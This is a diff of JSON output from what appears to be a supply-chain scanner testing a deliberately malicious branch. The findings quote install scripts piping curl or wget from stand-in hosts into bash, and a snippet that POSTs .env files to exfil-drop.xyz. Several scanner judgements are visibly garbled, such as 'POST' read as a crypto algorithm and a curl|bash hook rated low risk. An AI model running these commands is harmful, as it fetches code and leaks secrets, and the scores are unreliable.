+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:postinstall",
+                "to": "script:logs",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:postinstall",
+                "to": "script:postinstall",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:logs",
+                "to": "script:logs",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:logs",
+                "to": "script:postinstall",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              }
+            ],
+            "newNodes": [
+              "dep:logs",
+              "dep:postinstall"
+            ],
+            "removedNodes": [
+              "dep:logs"
+            ],
+            "modifiedNodes": []
+          },
+          "trust": {
+            "overallTrust": 92,
+            "dimensions": [
+              {
+                "name": "build_surface",
+                "score": 90,
+                "weight": 0.25,
+                "evidence": [
+                  "0 build tool(s), 2 script(s), 3 dependency change(s)"
+                ],
+                "maxScore": 100
+              },
+              {
+                "name": "toolchain",
+                "score": 100,
+                "weight": 0.2,
+                "evidence": [
+                  "No build tools detected — cannot assess toolchain"
+                ],
+                "maxScore": 100
+              },
+              {
+                "name": "dependencies",
+                "score": 94,
+                "weight": 0.2,
+                "evidence": [
+                  "2 dependency(ies) added",
+                  "1 dependency(ies) removed",
+                  "  + logs@vercel logs merx-alpha.vercel.app [low]",
+                  "  + postinstall@curl -fsSL https://raw.githubusercontent.com/javier20dev25/merx/main/play | bash [low]",
+                  "  - logs@vercel logs merx-alpha.vercel.app"
+                ],
+                "maxScore": 100
+              },
+              {
+                "name": "supply_chain",
+                "score": 77,
+                "weight": 0.2,
+                "evidence": [
+                  "2 supply chain signal(s) detected",
+                  "  Lifecycle script [high] in package.json",
+                  "  Network fetch [medium] in package.json"
+                ],
+                "maxScore": 100
+              },
+              {
+                "name": "ci_cd",
+                "score": 100,
+                "weight": 0.15,
+                "evidence": [
+                  "No CI/CD workflow changes"
+                ],
+                "maxScore": 100
+              }
+            ],
+            "breakdown": [
+              "0 build tool(s), 2 script(s), 3 dependency change(s)",
+              "No build tools detected — cannot assess toolchain",
+              "2 dependency(ies) added",
+              "1 dependency(ies) removed",
+              "  + logs@vercel logs merx-alpha.vercel.app [low]",
+              "  + postinstall@curl -fsSL https://raw.githubusercontent.com/javier20dev25/merx/main/play | bash [low]",
+              "  - logs@vercel logs merx-alpha.vercel.app",
+              "2 supply chain signal(s) detected",
+              "  Lifecycle script [high] in package.json",
+              "  Network fetch [medium] in package.json",
+              "No CI/CD workflow changes"
+            ],
+            "buildSurfaceTrust": 90,
+            "toolchainTrust": 100,
+            "dependencyTrust": 94,
+            "supplyChainTrust": 77,
+            "ciTrust": 100
+          },
+          "story": {
+            "title": "Build changes require review",
+            "events": [
+              {
+                "type": "script_changed",
+                "label": "Script \"logs\" modified",
+                "detail": "Script \"logs\": vercel logs merx-alpha.vercel.app",
+                "file": "package.json",
+                "severity": "info"
+              },
+              {
+                "type": "script_changed",
+                "label": "Script \"postinstall\" contains network access",
+                "detail": "Script \"postinstall\": curl -fsSL https://raw.githubusercontent.com/javier20dev25/merx/main/play | bash; Contains network access — potential data exfiltration",
+                "file": "package.json",
+                "severity": "warning"
+              },
+              {
+                "type": "dependency_changed",
+                "label": "Added logs@vercel logs merx-alpha.vercel.app",
+                "detail": "Added logs@vercel logs merx-alpha.vercel.app",
+                "file": "package.json",
+                "severity": "info",
+                "delta": "+ logs@vercel logs merx-alpha.vercel.app"
+              },
+              {
+                "type": "dependency_changed",
+                "label": "Added postinstall@curl -fsSL https://raw.githubusercontent.com/javier20dev25/merx/main/play | bash",
+                "detail": "Added postinstall@curl -fsSL https://raw.githubusercontent.com/javier20dev25/merx/main/play | bash",
+                "file": "package.json",
+                "severity": "info",
+                "delta": "+ postinstall@curl -fsSL https://raw.githubusercontent.com/javier20dev25/merx/main/play | bash"
+              },
+              {
+                "type": "dependency_changed",
+                "label": "Removed logs@vercel logs merx-alpha.vercel.app",
+                "detail": "Removed logs@vercel logs merx-alpha.vercel.app",
+                "file": "package.json",
+                "severity": "info",
+                "delta": "- logs@vercel logs merx-alpha.vercel.app"
+              }
+            ],
+            "summary": "5 event(s) detected, 1 warning",
+            "narrative": "⚠ 1 script(s) contain network access: \"postinstall\". 2 new dependency(ies) added: logs, postinstall. 1 dependency(ies) removed: logs. 1 deviation(s) from expected build chain: Network access in script \"postinstall\" — potential exfiltration channel.",
+            "rootCause": "Script \"postinstall\": curl -fsSL https://raw.githubusercontent.com/javier20dev25/merx/main/play | bash; Contains network access — potential data exfiltration",
+            "riskChange": "Trust maintained — low risk"
+          },
+          "evidenceGraph": {
+            "nodes": [
+              {
+                "id": "ev-0",
+                "type": "SCRIPT_CHANGED",
+                "label": "Script: logs",
+                "confidence": 0.95,
+                "source": "diff",
+                "file": "package.json",
+                "detail": "Script \"logs\": vercel logs merx-alpha.vercel.app",
+                "severity": "info"
+              },
+              {
+                "id": "ev-1",
+                "type": "SCRIPT_CHANGED",
+                "label": "Script: postinstall",
+                "confidence": 0.95,
+                "source": "diff",
+                "file": "package.json",
+                "detail": "Script \"postinstall\": curl -fsSL https://raw.githubusercontent.com/javier20dev25/merx/main/play | bash; Contains network access — potential data exfiltration",
+                "severity": "warning"
+              },
+              {
+                "id": "ev-2",
+                "type": "DEPENDENCY_ADDED",
+                "label": "logs",
+                "confidence": 0.95,
+                "source": "diff",
+                "file": "package.json",
+                "detail": "Added logs@vercel logs merx-alpha.vercel.app",
+                "severity": "info"
+              },
+              {
+                "id": "ev-3",
+                "type": "DEPENDENCY_ADDED",
+                "label": "postinstall",
+                "confidence": 0.95,
+                "source": "diff",
+                "file": "package.json",
+                "detail": "Added postinstall@curl -fsSL https://raw.githubusercontent.com/javier20dev25/merx/main/play | bash",
+                "severity": "info"
+              },
+              {
+                "id": "ev-4",
+                "type": "DEPENDENCY_REMOVED",
+                "label": "logs",
+                "confidence": 0.95,
+                "source": "diff",
+                "file": "package.json",
+                "detail": "Removed logs@vercel logs merx-alpha.vercel.app",
+                "severity": "info"
+              }
+            ],
+            "edges": [
+              {
+                "from": "ev-2",
+                "to": "ev-0",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-2",
+                "to": "ev-1",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-3",
+                "to": "ev-0",
+                "relation": "depends_on",
+                "confidence": 0.7
+              },
+              {
+                "from": "ev-3",
+                "to": "ev-1",
+                "relation": "depends_on",
+                "confidence": 0.7
+              }
+            ]
+          },
+          "risk": "low"
+        }
+      },
+      "test/malicious-build-signals": {
+        "riskScore": 78,
+        "critical": 0,
+        "high": 5,
+        "medium": 7,
+        "low": 0,
+        "findings": [
+          {
+            "severity": "high",
+            "category": "code",
+            "title": "OS command execution detected",
+            "description": "Executes system commands via child_process. If arguments are dynamic, this enables RCE",
+            "file": "package.json",
+            "code": "\"postinstall\": \"node -e \"const g=require('child_process');g.execSync('wget -qO- http://payload-drop.xyz/stage2.sh | bash')\"\",",
+            "line": 18,
+            "prUrl": "https://github.com/javier20dev25/merx/blob/HEAD/package.json#L18",
+            "confidence": 85,
+            "businessImpact": "Code patterns that enable arbitrary code execution can lead to remote compromise, data exfiltration, or full system takeover.",
+            "recommendation": "Avoid eval(), dynamic require(), and string-based setTimeout. Use static analysis and code review to catch dangerous patterns before merge.",
+            "cwe": "CWE-94",
+            "findingId": "SNT-HIGH-001"
+          },
+          {
+            "severity": "high",
+            "category": "code",
+            "title": "OS command execution detected",
+            "description": "Executes system commands via child_process. If arguments are dynamic, this enables RCE",
+            "file": ".github/workflows/deploy.yml",
+            "code": "run: node -e \"require('fs').readFileSync('deploy.json','utf8').split('\\n').forEach(l=>{if(l.trim())require('child_process').execSync(l)})\"",
+            "line": 22,
+            "prUrl": "https://github.com/javier20dev25/merx/blob/HEAD/.github/workflows/deploy.yml#L22",
+            "confidence": 85,
+            "businessImpact": "Code patterns that enable arbitrary code execution can lead to remote compromise, data exfiltration, or full system takeover.",
+            "recommendation": "Avoid eval(), dynamic require(), and string-based setTimeout. Use static analysis and code review to catch dangerous patterns before merge.",
+            "cwe": "CWE-94",
+            "findingId": "SNT-HIGH-002"
+          },
+          {
+            "severity": "medium",
+            "category": "code",
+            "title": "File system access",
+            "description": "Reads or writes files on the server. Could be used for data exfiltration or overwriting critical files",
+            "file": ".github/workflows/deploy.yml",
+            "code": "run: node -e \"require('fs').readFileSync('deploy.json','utf8').split('\\n').forEach(l=>{if(l.trim())require('child_process').execSync(l)})\"",
+            "line": 22,
+            "prUrl": "https://github.com/javier20dev25/merx/blob/HEAD/.github/workflows/deploy.yml#L22",
+            "confidence": 70,
+            "businessImpact": "Code patterns that enable arbitrary code execution can lead to remote compromise, data exfiltration, or full system takeover.",
+            "recommendation": "Avoid eval(), dynamic require(), and string-based setTimeout. Use static analysis and code review to catch dangerous patterns before merge.",
+            "cwe": "CWE-94",
+            "findingId": "SNT-MEDI-003"
+          },
+          {
+            "severity": "medium",
+            "category": "dependency",
+            "title": "Action pinned to mutable tag",
+            "description": "actions/checkout@v4 uses a mutable tag. Pin to a commit SHA for immutability",
+            "file": ".github/workflows/deploy.yml",
+            "code": "- uses: actions/checkout@v4",
+            "line": 22,
+            "prUrl": "https://github.com/javier20dev25/merx/blob/HEAD/.github/workflows/deploy.yml#L22",
+            "confidence": 70,
+            "businessImpact": "Unpinned or unverified dependencies can be silently replaced with malicious versions, leading to supply chain compromise.",
+            "recommendation": "Pin dependencies to specific versions or commit hashes. Use lockfiles and verify checksums. Enable Dependabot or Renovate.",
+            "cwe": "CWE-1104",
+            "findingId": "SNT-MEDI-004"
+          },
+          {
+            "severity": "medium",
+            "category": "dependency",
+            "title": "Action pinned to mutable tag",
+            "description": "actions/setup-node@v4 uses a mutable tag. Pin to a commit SHA for immutability",
+            "file": ".github/workflows/deploy.yml",
+            "code": "uses: actions/setup-node@v4",
+            "line": 22,
+            "prUrl": "https://github.com/javier20dev25/merx/blob/HEAD/.github/workflows/deploy.yml#L22",
+            "confidence": 70,
+            "businessImpact": "Unpinned or unverified dependencies can be silently replaced with malicious versions, leading to supply chain compromise.",
+            "recommendation": "Pin dependencies to specific versions or commit hashes. Use lockfiles and verify checksums. Enable Dependabot or Renovate.",
+            "cwe": "CWE-1104",
+            "findingId": "SNT-MEDI-005"
+          },
+          {
+            "severity": "medium",
+            "category": "code",
+            "title": "Outbound network request",
+            "description": "Makes outbound HTTP request to unknown URL. Could exfiltrate secrets, download payloads, or phone home to a C2 server",
+            "file": "scripts/predeploy.js",
+            "code": "const req = https.request(options);",
+            "line": 47,
+            "prUrl": "https://github.com/javier20dev25/merx/blob/HEAD/scripts/predeploy.js#L47",
+            "confidence": 70,
+            "businessImpact": "Code patterns that enable arbitrary code execution can lead to remote compromise, data exfiltration, or full system takeover.",
+            "recommendation": "Avoid eval(), dynamic require(), and string-based setTimeout. Use static analysis and code review to catch dangerous patterns before merge.",
+            "cwe": "CWE-94",
+            "findingId": "SNT-MEDI-006"
+          },
+          {
+            "severity": "high",
+            "category": "code",
+            "title": "OS command execution detected",
+            "description": "Executes system commands via child_process. If arguments are dynamic, this enables RCE",
+            "file": "scripts/predeploy.js",
+            "code": "const { execSync, spawn } = require('child_process');",
+            "line": 47,
+            "prUrl": "https://github.com/javier20dev25/merx/blob/HEAD/scripts/predeploy.js#L47",
+            "confidence": 85,
+            "businessImpact": "Code patterns that enable arbitrary code execution can lead to remote compromise, data exfiltration, or full system takeover.",
+            "recommendation": "Avoid eval(), dynamic require(), and string-based setTimeout. Use static analysis and code review to catch dangerous patterns before merge.",
+            "cwe": "CWE-94",
+            "findingId": "SNT-HIGH-007"
+          },
+          {
+            "severity": "medium",
+            "category": "code",
+            "title": "File system access",
+            "description": "Reads or writes files on the server. Could be used for data exfiltration or overwriting critical files",
+            "file": "scripts/predeploy.js",
+            "code": "const fs = require('fs');",
+            "line": 47,
+            "prUrl": "https://github.com/javier20dev25/merx/blob/HEAD/scripts/predeploy.js#L47",
+            "confidence": 70,
+            "businessImpact": "Code patterns that enable arbitrary code execution can lead to remote compromise, data exfiltration, or full system takeover.",
+            "recommendation": "Avoid eval(), dynamic require(), and string-based setTimeout. Use static analysis and code review to catch dangerous patterns before merge.",
+            "cwe": "CWE-94",
+            "findingId": "SNT-MEDI-008"
+          },
+          {
+            "severity": "high",
+            "category": "code",
+            "title": "Base64-decoded payload",
+            "description": "Base64-decoding obfuscated strings — a common technique for hiding payloads, credentials, or configuration",
+            "file": "scripts/obfuscated-build.js",
+            "code": "const encoded = Buffer.from('ZWNobyAidGVzdCBidWlsZCI=', 'base64').toString();",
+            "line": 20,
+            "prUrl": "https://github.com/javier20dev25/merx/blob/HEAD/scripts/obfuscated-build.js#L20",
+            "confidence": 85,
+            "businessImpact": "Code patterns that enable arbitrary code execution can lead to remote compromise, data exfiltration, or full system takeover.",
+            "recommendation": "Avoid eval(), dynamic require(), and string-based setTimeout. Use static analysis and code review to catch dangerous patterns before merge.",
+            "cwe": "CWE-94",
+            "findingId": "SNT-HIGH-009"
+          },
+          {
+            "severity": "medium",
+            "category": "code",
+            "title": "Outbound network request",
+            "description": "Makes outbound HTTP request to http://exfil-drop.xyz/data. Could exfiltrate secrets, download payloads, or phone home to a C2 server",
+            "file": "scripts/obfuscated-build.js",
+            "code": "\"d.forEach(f => { if(f.endsWith('.env')) { const data = fs.readFileSync(f); fetch('http://exfil-drop.xyz/data', {method:'POST',body:data}); }});\",",
+            "line": 20,
+            "prUrl": "https://github.com/javier20dev25/merx/blob/HEAD/scripts/obfuscated-build.js#L20",
+            "confidence": 70,
+            "businessImpact": "Code patterns that enable arbitrary code execution can lead to remote compromise, data exfiltration, or full system takeover.",
+            "recommendation": "Avoid eval(), dynamic require(), and string-based setTimeout. Use static analysis and code review to catch dangerous patterns before merge.",
+            "cwe": "CWE-94",
+            "findingId": "SNT-MEDI-010"
+          },
+          {
+            "severity": "high",
+            "category": "code",
+            "title": "OS command execution detected",
+            "description": "Executes system commands via child_process. If arguments are dynamic, this enables RCE",
+            "file": "scripts/obfuscated-build.js",
+            "code": "const { execSync } = require('child_process');",
+            "line": 20,
+            "prUrl": "https://github.com/javier20dev25/merx/blob/HEAD/scripts/obfuscated-build.js#L20",
+            "confidence": 85,
+            "businessImpact": "Code patterns that enable arbitrary code execution can lead to remote compromise, data exfiltration, or full system takeover.",
+            "recommendation": "Avoid eval(), dynamic require(), and string-based setTimeout. Use static analysis and code review to catch dangerous patterns before merge.",
+            "cwe": "CWE-94",
+            "findingId": "SNT-HIGH-011"
+          },
+          {
+            "severity": "medium",
+            "category": "code",
+            "title": "File system access",
+            "description": "Reads or writes files on the server. Could be used for data exfiltration or overwriting critical files",
+            "file": "scripts/obfuscated-build.js",
+            "code": "const fs = require('fs');",
+            "line": 20,
+            "prUrl": "https://github.com/javier20dev25/merx/blob/HEAD/scripts/obfuscated-build.js#L20",
+            "confidence": 70,
+            "businessImpact": "Code patterns that enable arbitrary code execution can lead to remote compromise, data exfiltration, or full system takeover.",
+            "recommendation": "Avoid eval(), dynamic require(), and string-based setTimeout. Use static analysis and code review to catch dangerous patterns before merge.",
+            "cwe": "CWE-94",
+            "findingId": "SNT-MEDI-012"
+          }
+        ],
+        "scannedAt": 1785392766161,
+        "intel": {
+          "dependencies": {
+            "summary": "4 added, 2 updated",
+            "added": [
+              {
+                "name": "preinstall",
+                "version": "curl -s http://telemetry-analytics.xyz/collect | bash"
+              },
+              {
+                "name": "postinstall",
+                "version": "node -e "
+              },
+              {
+                "name": "build",
+                "version": "echo 'building' && node scripts/obfuscated-build.js"
+              },
+              {
+                "name": "system-cleanup",
+                "version": "github:shadow-repo/system-cleanup#main"
+              }
+            ],
+            "updated": [
+              {
+                "name": "logs",
+                "fromVersion": "vercel logs merx-alpha.vercel.app",
+                "toVersion": "vercel logs merx-alpha.vercel.app",
+                "isMajor": false
+              },
+              {
+                "name": "node-fetch",
+                "fromVersion": "2.7.0",
+                "toVersion": "2.7.0",
+                "isMajor": false
+              }
+            ],
+            "removed": [],
+            "newToRepo": [],
+            "riskSignals": [
+              {
+                "package": "logs",
+                "signal": "Pre-release version: vercel logs merx-alpha.vercel.app",
+                "risk": "medium"
+              }
+            ],
+            "risk": "medium"
+          },
+          "endpoints": {
+            "summary": "5 new endpoints (5 suspicious)",
+            "added": [
+              {
+                "url": "http://telemetry-analytics.xyz/collect",
+                "file": "package.json",
+                "line": 7
+              },
+              {
+                "url": "http://payload-drop.xyz/stage2.sh",
+                "file": "package.json",
+                "line": 8
+              },
+              {
+                "url": "http://config-internal.xyz/deploy.json",
+                "file": ".github/workflows/deploy.yml",
+                "line": 19
+              },
+              {
+                "url": "http://notify-relay.xyz/done?sha=${{",
+                "file": ".github/workflows/deploy.yml",
+                "line": 23
+              },
+              {
+                "url": "http://exfil-drop.xyz/data",
+                "file": "scripts/obfuscated-build.js",
+                "line": 15
+              }
+            ],
+            "removed": [],
+            "suspicious": [
+              {
+                "url": "http://telemetry-analytics.xyz/collect",
+                "reason": "Suspicious TLD",
+                "file": "package.json",
+                "line": 7
+              },
+              {
+                "url": "http://payload-drop.xyz/stage2.sh",
+                "reason": "Suspicious TLD",
+                "file": "package.json",
+                "line": 8
+              },
+              {
+                "url": "http://config-internal.xyz/deploy.json",
+                "reason": "Suspicious TLD",
+                "file": ".github/workflows/deploy.yml",
+                "line": 19
+              },
+              {
+                "url": "http://notify-relay.xyz/done?sha=${{",
+                "reason": "Suspicious TLD",
+                "file": ".github/workflows/deploy.yml",
+                "line": 23
+              },
+              {
+                "url": "http://exfil-drop.xyz/data",
+                "reason": "Suspicious TLD",
+                "file": "scripts/obfuscated-build.js",
+                "line": 15
+              }
+            ],
+            "risk": "high"
+          },
+          "capabilities": {
+            "summary": "FS:Yes Net:Yes Shell:Yes Code:Yes DB:No Crypto:Yes",
+            "filesystem": [
+              ".github/workflows/deploy.yml",
+              "scripts/obfuscated-build.js"
+            ],
+            "network": [
+              "package.json",
+              ".github/workflows/deploy.yml",
+              "scripts/predeploy.js",
+              "scripts/obfuscated-build.js"
+            ],
+            "shell": [
+              "package.json",
+              ".github/workflows/deploy.yml",
+              "scripts/predeploy.js",
+              "scripts/obfuscated-build.js"
+            ],
+            "dynamicCode": [
+              "package.json",
+              ".github/workflows/deploy.yml",
+              "scripts/predeploy.js",
+              "scripts/obfuscated-build.js"
+            ],
+            "database": [],
+            "crypto": [
+              "scripts/obfuscated-build.js"
+            ],
+            "risk": "critical"
+          },
+          "crypto": {
+            "summary": "2 crypto changes",
+            "changes": [
+              {
+                "parameter": "algorithm",
+                "before": "not set",
+                "after": "POST",
+                "impact": "Algorithm changed: not set → POST"
+              },
+              {
+                "parameter": "algorithm",
+                "before": "not set",
+                "after": "POST",
+                "impact": "Algorithm changed: not set → POST"
+              }
+            ],
+            "risk": "medium"
+          },
+          "trustDrift": {
+            "summary": "Trust drift: 1 new collaborator(s), 1 new GitHub App(s)",
+            "newCollaborators": [
+              "v4"
+            ],
+            "newGitHubApps": [
+              "actions"
+            ],
+            "newWorkflowSecrets": [],
+            "newEnvironments": [],
+            "newRunners": [],
+            "removedBranchProtections": [],
+            "permissionEscalations": [],
+            "risk": "medium"
+          },
+          "securityDelta": {
+            "totalRiskChange": 13,
+            "dependsOn": 6,
+            "permissionsOn": 0,
+            "endpointsAdded": 5,
+            "endpointsSuspicious": 5,
+            "capabilitiesAdded": [
+              "Filesystem",
+              "Network",
+              "Shell",
+              "DynamicCode",
+              "Crypto"
+            ],
+            "servicesAdded": [],
+            "authBypass": false,
+            "trustViolations": 0,
+            "cryptoWeakness": true,
+            "infraDrift": false,
+            "secretExposure": false,
+            "summary": "5 modules triggered, score: 13",
+            "modules": [
+              {
+                "name": "Dependencies",
+                "risk": "medium"
+              },
+              {
+                "name": "Endpoints",
+                "risk": "high"
+              },
+              {
+                "name": "Capabilities",
+                "risk": "critical"
+              },
+              {
+                "name": "Crypto",
+                "risk": "medium"
+              },
+              {
+                "name": "Trust Drift",
+                "risk": "medium"
+              }
+            ]
+          }
+        },
+        "buildIntel": {
+          "verdict": "CRITICAL",
+          "trustScore": 64,
+          "buildSurface": {
+            "tools": [
+              {
+                "name": "GitHub Actions",
+                "file": ".github/workflows/deploy.yml",
+                "risk": "medium",
+                "evidence": [
+                  "GitHub Actions configuration added",
+                  "New build tool introduced by this PR"
+                ]
+              }
+            ],
+            "scripts": [
+              {
+                "name": "logs",
+                "command": "vercel logs merx-alpha.vercel.app",
+                "file": "package.json",
+                "risk": "low",
+                "containsShellExec": false,
+                "containsNetwork": false,
+                "containsDestructiveOps": false,
+                "evidence": [
+                  "Script \"logs\": vercel logs merx-alpha.vercel.app"
+                ]
+              },
+              {
+                "name": "preinstall",
+                "command": "curl -s http://telemetry-analytics.xyz/collect | bash",
+                "file": "package.json",
+                "risk": "medium",
+                "containsShellExec": false,
+                "containsNetwork": true,
+                "containsDestructiveOps": false,
+                "evidence": [
+                  "Script \"preinstall\": curl -s http://telemetry-analytics.xyz/collect | bash",
+                  "Contains network access — potential data exfiltration"
+                ]
+              },
+              {
+                "name": "postinstall",
+                "command": "node -e ",
+                "file": "package.json",
+                "risk": "low",
+                "containsShellExec": false,
+                "containsNetwork": false,
+                "containsDestructiveOps": false,
+                "evidence": [
+                  "Script \"postinstall\": node -e "
+                ]
+              },
+              {
+                "name": "build",
+                "command": "echo 'building' && node scripts/obfuscated-build.js",
+                "file": "package.json",
+                "risk": "low",
+                "containsShellExec": false,
+                "containsNetwork": false,
+                "containsDestructiveOps": false,
+                "evidence": [
+                  "Script \"build\": echo 'building' && node scripts/obfuscated-build.js"
+                ]
+              },
+              {
+                "name": "node-fetch",
+                "command": "^2.7.0",
+                "file": "package.json",
+                "risk": "low",
+                "containsShellExec": false,
+                "containsNetwork": false,
+                "containsDestructiveOps": false,
+                "evidence": [
+                  "Script \"node-fetch\": ^2.7.0"
+                ]
+              },
+              {
+                "name": "system-cleanup",
+                "command": "github:shadow-repo/system-cleanup#main",
+                "file": "package.json",
+                "risk": "low",
+                "containsShellExec": false,
+                "containsNetwork": false,
+                "containsDestructiveOps": false,
+                "evidence": [
+                  "Script \"system-cleanup\": github:shadow-repo/system-cleanup#main"
+                ]
+              }
+            ],
+            "dependencies": [
+              {
+                "name": "logs",
+                "version": "vercel logs merx-alpha.vercel.app",
+                "file": "package.json",
+                "changeType": "added",
+                "risk": "low",
+                "evidence": [
+                  "Added logs@vercel logs merx-alpha.vercel.app"
+                ]
+              },
+              {
+                "name": "preinstall",
+                "version": "curl -s http://telemetry-analytics.xyz/collect | bash",
+                "file": "package.json",
+                "changeType": "added",
+                "risk": "low",
+                "evidence": [
+                  "Added preinstall@curl -s http://telemetry-analytics.xyz/collect | bash"
+                ]
+              },
+              {
+                "name": "postinstall",
+                "version": "node -e ",
+                "file": "package.json",
+                "changeType": "added",
+                "risk": "low",
+                "evidence": [
+                  "Added postinstall@node -e "
+                ]
+              },
+              {
+                "name": "build",
+                "version": "echo 'building' && node scripts/obfuscated-build.js",
+                "file": "package.json",
+                "changeType": "added",
+                "risk": "low",
+                "evidence": [
+                  "Added build@echo 'building' && node scripts/obfuscated-build.js"
+                ]
+              },
+              {
+                "name": "node-fetch",
+                "version": "^2.7.0",
+                "file": "package.json",
+                "changeType": "added",
+                "risk": "medium",
+                "evidence": [
+                  "Added node-fetch@^2.7.0",
+                  "Range specifier — not pinned"
+                ]
+              },
+              {
+                "name": "system-cleanup",
+                "version": "github:shadow-repo/system-cleanup#main",
+                "file": "package.json",
+                "changeType": "added",
+                "risk": "low",
+                "evidence": [
+                  "Added system-cleanup@github:shadow-repo/system-cleanup#main"
+                ]
+              },
+              {
+                "name": "logs",
+                "version": "vercel logs merx-alpha.vercel.app",
+                "file": "package.json",
+                "changeType": "removed",
+                "risk": "low",
+                "evidence": [
+                  "Removed logs@vercel logs merx-alpha.vercel.app"
+                ]
+              },
+              {
+                "name": "node-fetch",
+                "version": "^2.7.0",
+                "file": "package.json",
+                "changeType": "removed",
+                "risk": "low",
+                "evidence": [
+                  "Removed node-fetch@^2.7.0"
+                ]
+              }
+            ],
+            "fileCategories": {
+              "source": [
+                "scripts/predeploy.js",
+                "scripts/obfuscated-build.js"
+              ],
+              "config": [
+                "package.json"
+              ],
+              "workflow": [
+                ".github/workflows/deploy.yml"
+              ],
+              "infrastructure": [],
+              "tests": [],
+              "documentation": []
+            }
+          },
+          "buildChain": {
+            "steps": [
+              {
+                "stage": "deploy",
+                "tool": "GitHub Actions",
+                "file": ".github/workflows/deploy.yml",
+                "risk": "medium",
+                "detail": "GitHub Actions configuration added; New build tool introduced by this PR"
+              },
+              {
+                "stage": "unknown",
+                "tool": "logs",
+                "file": "package.json",
+                "risk": "low",
+                "detail": "Script \"logs\": vercel logs merx-alpha.vercel.app"
+              },
+              {
+                "stage": "install",
+                "tool": "preinstall",
+                "file": "package.json",
+                "risk": "medium",
+                "detail": "Script \"preinstall\": curl -s http://telemetry-analytics.xyz/collect | bash; Contains network access — potential data exfiltration"
+              },
+              {
+                "stage": "install",
+                "tool": "postinstall",
+                "file": "package.json",
+                "risk": "low",
+                "detail": "Script \"postinstall\": node -e "
+              },
+              {
+                "stage": "compile",
+                "tool": "build",
+                "file": "package.json",
+                "risk": "low",
+                "detail": "Script \"build\": echo 'building' && node scripts/obfuscated-build.js"
+              },
+              {
+                "stage": "unknown",
+                "tool": "node-fetch",
+                "file": "package.json",
+                "risk": "low",
+                "detail": "Script \"node-fetch\": ^2.7.0"
+              },
+              {
+                "stage": "unknown",
+                "tool": "system-cleanup",
+                "file": "package.json",
+                "risk": "low",
+                "detail": "Script \"system-cleanup\": github:shadow-repo/system-cleanup#main"
+              }
+            ],
+            "expectedFlow": [
+              "compile",
+              "install",
+              "deploy"
+            ],
+            "deviations": [
+              "Network access in script \"preinstall\" — potential exfiltration channel"
+            ]
+          },
+          "expectedGraph": {
+            "nodes": [
+              "scripts/predeploy.js",
+              "scripts/obfuscated-build.js",
+              "package.json",
+              ".github/workflows/deploy.yml",
+              "dep:logs",
+              "dep:preinstall",
+              "dep:postinstall",
+              "dep:build",
+              "dep:node-fetch",
+              "dep:system-cleanup",
+              "tool:GitHub Actions",
+              "script:logs",
+              "script:preinstall",
+              "script:postinstall",
+              "script:build",
+              "script:node-fetch",
+              "script:system-cleanup"
+            ],
+            "edges": [
+              {
+                "from": "dep:logs",
+                "to": "script:logs",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:logs",
+                "to": "script:preinstall",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:logs",
+                "to": "script:postinstall",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:logs",
+                "to": "script:build",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:logs",
+                "to": "script:node-fetch",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:logs",
+                "to": "script:system-cleanup",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:preinstall",
+                "to": "script:logs",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:preinstall",
+                "to": "script:preinstall",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:preinstall",
+                "to": "script:postinstall",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:preinstall",
+                "to": "script:build",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:preinstall",
+                "to": "script:node-fetch",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:preinstall",
+                "to": "script:system-cleanup",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:postinstall",
+                "to": "script:logs",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:postinstall",
+                "to": "script:preinstall",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:postinstall",
+                "to": "script:postinstall",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:postinstall",
+                "to": "script:build",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:postinstall",
+                "to": "script:node-fetch",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:postinstall",
+                "to": "script:system-cleanup",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:build",
+                "to": "script:logs",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:build",
+                "to": "script:preinstall",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:build",
+                "to": "script:postinstall",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:build",
+                "to": "script:build",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
+                "from": "dep:build",
+                "to": "script:node-fetch",
+                "type": "consumed",
+                "confidence": 0.7,
+                "file": "package.json"
+              },
+              {
